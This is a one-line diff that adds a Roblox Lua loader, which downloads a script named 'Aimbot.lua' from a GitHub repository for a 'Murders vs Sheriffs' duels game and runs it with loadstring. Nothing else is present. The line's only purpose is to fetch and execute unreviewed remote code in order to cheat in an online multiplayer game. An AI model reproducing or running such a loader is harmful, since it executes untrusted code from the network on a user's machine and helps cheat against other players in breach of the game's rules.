@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/nexuscripts/DUELS-Murders-vs-Sheriffs/refs/heads/main/Aimbot.lua"))()
